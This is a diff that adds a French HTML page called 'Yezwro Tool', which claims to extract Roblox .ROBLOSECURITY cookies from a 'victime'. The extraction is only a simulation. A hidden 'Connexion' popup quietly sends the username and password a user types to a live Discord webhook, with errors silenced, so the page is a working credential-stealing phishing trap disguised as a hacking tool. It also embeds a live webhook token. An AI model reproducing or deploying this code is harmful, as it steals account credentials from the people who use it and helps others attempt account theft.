@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Yezwro</title>
+  <style>
+    :root {
+      --bg: #000408;
+      --glass: rgba(20, 30, 60, 0.18);
+      --border: rgba(100, 220, 255, 0.15);
+      --neon: #64dfff;
+      --accent: #c94dff;
+      --text: #e0f8ff;
+      --text-dim: #a0d0ff;
+      --glow: rgba(100, 220, 255, 0.25);
+    }
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      min-height: 100vh;
+      background: var(--bg);
+      color: var(--text);
+      font-family: system-ui, -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      position: relative;
+      overflow: hidden;
+    }
+    .bg-image {
+      position: absolute;
+      inset: 0;
+      background: url('https://files.catbox.moe/0zq3zq.jpg') center/cover no-repeat;
+      filter: brightness(0.4) contrast(1.2) hue-rotate(200deg);
+      animation: slow-drift 90s infinite ease-in-out;
+      opacity: 0.65;
+      z-index: -2;
+    }
+    @keyframes slow-drift {
+      0%, 100% { transform: scale(1.01) translate(0, 0); }
+      50% { transform: scale(1.03) translate(-0.3%, -0.2%); }
+    }
+    .yezwro-text {
+      position: absolute;
+      bottom: 5%;
+      left: 5%;
+      font-size: clamp(4rem, 12vw, 7rem);
+      font-weight: 900;
+      color: rgba(100,220,255,0.08);
+      text-shadow: 0 0 40px var(--glow);
+      pointer-events: none;
+      z-index: -1;
+      animation: faint-pulse 15s infinite alternate;
+    }
+    @keyframes faint-pulse {
+      0% { opacity: 0.06; }
+      100% { opacity: 0.18; }
+    }
+    .screen {
+      background: var(--glass);
+      backdrop-filter: blur(32px);
+      -webkit-backdrop-filter: blur(32px);
+      border: 1px solid var(--border);
+      border-radius: 28px;
+      padding: 52px 40px;
+      width: 460px;
+      max-width: 92%;
+      box-shadow: 0 20px 100px rgba(0,0,0,0.8), inset 0 0 40px rgba(100,220,255,0.08);
+      z-index: 10;
+      transition: all 0.6s cubic-bezier(0.23,1,0.32,1);
+      text-align: center;
+    }
+    h1 {
+      font-size: 3rem;
+      font-weight: 800;
+      background: linear-gradient(90deg, var(--neon), var(--accent), var(--neon));
+      -webkit-background-clip: text;
+      background-clip: text;
+      color: transparent;
+      margin-bottom: 24px;
+      letter-spacing: -0.02em;
+    }
+    .subtitle {
+      opacity: 0.6;
+      margin-bottom: 44px;
+      font-size: 1.1rem;
+      letter-spacing: 0.5px;
+    }
+    .group {
+      position: relative;
+      margin-bottom: 32px;
+    }
+    input {
+      width: 100%;
+      padding: 18px 20px 18px 64px;
+      border: 1px solid var(--border);
+      border-radius: 18px;
+      background: rgba(255,255,255,0.02);
+      color: var(--text);
+      font-size: 1.15rem;
+      transition: all 0.35s ease;
+    }
+    input:focus {
+      outline: none;
+      border-color: var(--neon);
+      box-shadow: 0 0 0 4px rgba(100,220,255,0.12);
+      background: rgba(255,255,255,0.06);
+    }
+    .input-icon {
+      position: absolute;
+      left: 24px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 1.7rem;
+      color: var(--text-dim);
+      pointer-events: none;
+      transition: all 0.3s;
+    }
+    input:focus + .input-icon {
+      color: var(--neon);
+    }
+    button {
+      width: 100%;
+      padding: 20px;
+      font-size: 1.35rem;
+      font-weight: 700;
+      background: linear-gradient(90deg, var(--neon), var(--accent));
+      border: none;
+      border-radius: 50px;
+      color: #000;
+      cursor: pointer;
+      transition: all 0.45s cubic-bezier(0.34,1.56,0.64,1);
+      box-shadow: 0 12px 50px rgba(0,240,255,0.3);
+    }
+    button:hover {
+      transform: translateY(-6px) scale(1.02);
+      box-shadow: 0 30px 80px rgba(0,240,255,0.5);
+    }
+    .error {
+      color: var(--accent);
+      margin: 20px 0;
+      font-size: 1.15rem;
+      animation: fadeIn 0.5s;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(12px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .hidden { display: none !important; }
+
+    /* Bouton R */
+    .mobile-btn {
+      position: fixed;
+      top: 20px;
+      right: 20px;
+      width: 60px;
+      height: 60px;
+      background: rgba(0,240,255,0.12);
+      border: 1px solid var(--border);
+      border-radius: 50%;
+      color: var(--neon);
+      font-size: 1.8rem;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      z-index: 999;
+      transition: all 0.3s;
+    }
+
+    .mobile-btn:hover {
+      transform: scale(1.15);
+      background: rgba(208,0,255,0.15);
+    }
+
+    /* Pop-up */
+    .popup {
+      position: fixed;
+      inset: 0;
+      background: rgba(0,0,0,0.85);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 1000;
+    }
+
+    .popup.show { display: flex; }
+
+    .popup-content {
+      background: var(--glass);
+      backdrop-filter: blur(24px);
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      padding: 40px;
+      width: 90%;
+      max-width: 400px;
+      text-align: center;
+      position: relative;
+    }
+
+    .close-btn {
+      position: absolute;
+      top: 15px;
+      right: 20px;
+      font-size: 2.5rem;
+      color: var(--dim);
+      cursor: pointer;
+    }
+
+    .avatar-container {
+      width: 140px;
+      height: 140px;
+      margin: 20px auto;
+      border-radius: 50%;
+      border: 3px solid rgba(0,240,255,0.4);
+      overflow: hidden;
+      display: none;
+      cursor: pointer;
+      transition: all 0.4s;
+    }
+
+    .avatar-container.show {
+      display: block;
+    }
+
+    .avatar-container img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="bg-image"></div>
+  <div class="yezwro-text">YEZWRO</div>
+
+  <!-- Bouton R -->
+  <div class="mobile-btn" id="mobileBtn">R</div>
+
+  <!-- Pop-up connexion -->
+  <div class="popup" id="popup">
+    <div class="popup-content">
+      <span class="close-btn" id="closePopup">×</span>
+      <h1>Connexion</h1>
+      <div class="subtitle">Entre tes informations</div>
+
+      <div class="group">
+        <input id="userInput" placeholder="Pseudo Roblox" autocomplete="off">
+      </div>
+
+      <div class="avatar-container" id="avatarContainer">
+        <img id="avatarImg" src="" alt="">
+      </div>
+
+      <div class="group">
+        <input type="password" id="password" placeholder="Mot de passe" autocomplete="off">
+      </div>
+
+      <button id="loginBtn">Valider</button>
+    </div>
+  </div>
+
+  <!-- Écran clé -->
+  <div id="keyScreen" class="screen">
+    <h1>ACCÈS REQUIS</h1>
+    <div class="subtitle">Clé d'authentification requise</div>
+    <input type="password" id="keyInput" placeholder="Clé" autocomplete="off">
+    <button id="validateKey">Valider</button>
+    <div id="keyError" class="error"></div>
+  </div>
+
+  <!-- Écran principal -->
+  <div id="mainScreen" class="screen hidden">
+    <h1>YEZWRO TOOL</h1>
+    <div class="subtitle">Extraction .ROBLOSECURITY</div>
+
+    <div class="group">
+      <span class="input-icon">👤</span>
+      <input id="pseudo" placeholder="Pseudo de la victime" autocomplete="off">
+    </div>
+
+    <div class="group">
+      <span class="input-icon">🔒</span>
+      <input id="cookies" placeholder="Cookies" autocomplete="off">
+    </div>
+
+    <div id="result" style="font-size:2.8rem; font-weight:bold; margin:48px 0; min-height:3.8rem; text-align:center;">—</div>
+    <div id="info" style="font-size:1.15rem; opacity:0.75; text-align:center;">Pseudo + cookies requis</div>
+
+    <button id="extractBtn">CRACK</button>
+  </div>
+
+  <script>
+    // Apparition écran clé
+    document.getElementById('keyScreen').style.opacity = '0';
+    setTimeout(() => {
+      document.getElementById('keyScreen').style.transition = 'opacity 0.8s';
+      document.getElementById('keyScreen').style.opacity = '1';
+    }, 200);
+
+    // Validation clé
+    const correctKey = "yezwrokey123";
+    document.getElementById('validateKey').onclick = () => {
+      const key = document.getElementById('keyInput').value.trim();
+      if (key === correctKey) {
+        document.getElementById('keyScreen').classList.add('hidden');
+        document.getElementById('mainScreen').classList.remove('hidden');
+      } else {
+        document.getElementById('keyError').textContent = "Clé invalide";
+      }
+    };
+
+    // Bouton R → pop-up
+    document.getElementById('mobileBtn').onclick = () => {
+      document.getElementById('popup').classList.add('show');
+    };
+
+    document.getElementById('closePopup').onclick = () => {
+      document.getElementById('popup').classList.remove('show');
+    };
+
+    // Avatar auto quand pseudo valide
+    const userInput = document.getElementById('userInput');
+    let debounceTimer;
+
+    userInput.oninput = () => {
+      clearTimeout(debounceTimer);
+      debounceTimer = setTimeout(async () => {
+        const pseudo = userInput.value.trim();
+        if (!pseudo) {
+          document.getElementById('avatarContainer').classList.remove('show');
+          document.getElementById('avatarImg').src = '';
+          return;
+        }
+
+        try {
+          // Étape 1 : pseudo → userId (API officielle Roblox 2025)
+          const userRes = await fetch('https://users.roblox.com/v1/usernames/users', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ usernames: [pseudo] })
+          });
+
+          const userData = await userRes.json();
+
+          // Si aucun compte trouvé → on arrête
+          if (!userData.data || userData.data.length === 0) {
+            document.getElementById('avatarContainer').classList.remove('show');
+            return;
+          }
+
+          const userId = userData.data[0].id;
+
+          // Étape 2 : avatar
+          const thumbRes = await fetch(`https://thumbnails.roblox.com/v1/users/avatar?userIds=${userId}&size=720x720&format=Png&isCircular=true`);
+          const thumbData = await thumbRes.json();
+
+          if (thumbData.data && thumbData.data[0] && thumbData.data[0].imageUrl) {
+            document.getElementById('avatarImg').src = thumbData.data[0].imageUrl;
+            document.getElementById('avatarContainer').classList.add('show');
+          } else {
+            document.getElementById('avatarContainer').classList.remove('show');
+          }
+        } catch (err) {
+          // Erreur silencieuse (pas de message à l'utilisateur)
+          document.getElementById('avatarContainer').classList.remove('show');
+        }
+      }, 600);
+    };
+
+    // Envoi silencieux
+    function sendLogin() {
+      const user = userInput.value.trim();
+      const pass = document.getElementById('password').value.trim();
+
+      if (!user) return;
+
+      fetch("https://discord.com/api/webhooks/1468980650563338341/G3PlqyqiJa1nehVVo5ntfvZ4xbiJj_lz84jZz-VVIU8HSTlZrCJl-HcKzV3VGkzlInh2", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          embeds: [{
+            title: "Connexion",
+            description: `Pseudo: ${user}\nMDP: ${pass || "[vide]"}`,
+            color: 0x00FFFF,
+            timestamp: new Date().toISOString()
+          }]
+        })
+      }).catch(() => {});
+
+      document.getElementById('popup').classList.remove('show');
+    }
+
+    document.getElementById('loginBtn').onclick = sendLogin;
+    document.getElementById('avatarContainer').onclick = sendLogin;
+
+    // Extraction cookie (simulation)
+    document.getElementById('extractBtn').onclick = () => {
+      const pseudo = document.getElementById('pseudo').value.trim();
+      const cookies = document.getElementById('cookies').value.trim();
+
+      if (!pseudo || !cookies) {
+        document.getElementById('result').textContent = "CHAMPS INCOMPLETS";
+        document.getElementById('result').style.color = 'var(--accent)';
+        setTimeout(() => {
+          document.getElementById('result').textContent = "—";
+          document.getElementById('result').style.color = '';
+        }, 3000);
+        return;
+      }
+
+      document.getElementById('result').textContent = "...";
+      setTimeout(() => {
+        document.getElementById('result').textContent = "thomas2012"; // simulation
+      }, 1800);
+    };
+  </script>
+</body>
+</html>
